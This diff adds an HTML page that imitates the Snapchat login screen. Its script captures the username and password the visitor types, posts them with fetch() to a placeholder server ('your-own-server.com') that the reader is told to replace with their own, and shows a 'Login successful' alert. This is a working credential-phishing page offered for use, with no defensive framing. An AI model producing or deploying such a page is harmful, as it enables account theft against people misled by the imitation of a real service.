@@ -1,0 +1,85 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Snapchat Login</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: #f0f0f0;
+      text-align: center;
+      padding: 50px;
+    }
+    h1 {
+      color: #0077cc;
+    }
+    form {
+      background: white;
+      padding: 30px;
+      border-radius: 10px;
+      box-shadow: 0 0 10px rgba(0,0,0,0.1);
+      margin-top: 20px;
+    }
+    input[type="text"], input[type="password"] {
+      width: 100%;
+      padding: 10px;
+      margin: 10px 0;
+      border: 1px solid #ccc;
+      border-radius: 5px;
+    }
+    input[type="submit"] {
+      background-color: #0077cc;
+      color: white;
+      border: none;
+      padding: 10px 20px;
+      border-radius: 5px;
+      cursor: pointer;
+    }
+    input[type="submit"]:hover {
+      background-color: #005fa3;
+    }
+  </style>
+</head>
+<body>
+  <h1>Snapchat Login</h1>
+  <form id="loginForm">
+    <label for="username">Username:</label>
+    <input type="text" id="username" name="username" required>
+
+    <label for="password">Password:</label>
+    <input type="password" id="password" name="password" required>
+
+    <input type="submit" value="Login">
+  </form>
+
+  <script>
+    document.getElementById("loginForm").addEventListener("submit", function (e) {
+      e.preventDefault(); // Prevent the form from submitting normally
+
+      const username = document.getElementById("username").value;
+      const password = document.getElementById("password").value;
+
+      // Replace the URL below with your own server or API endpoint
+      const serverUrl = "https://your-own-server.com/login";
+
+      // Send the data to your server using fetch
+      fetch(serverUrl, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json"
+        },
+        body: JSON.stringify({ username, password })
+      })
+      .then(response => response.json())
+      .then(data => {
+        alert("Login successful! Your data has been sent.");
+        // Optionally: Clear the form
+        document.getElementById("loginForm").reset();
+      })
+      .catch(error => {
+        console.error("Error:", error);
+        alert("An error occurred. Try again later.");
+      });
+    });
+  </script>
+</body>
+</html>
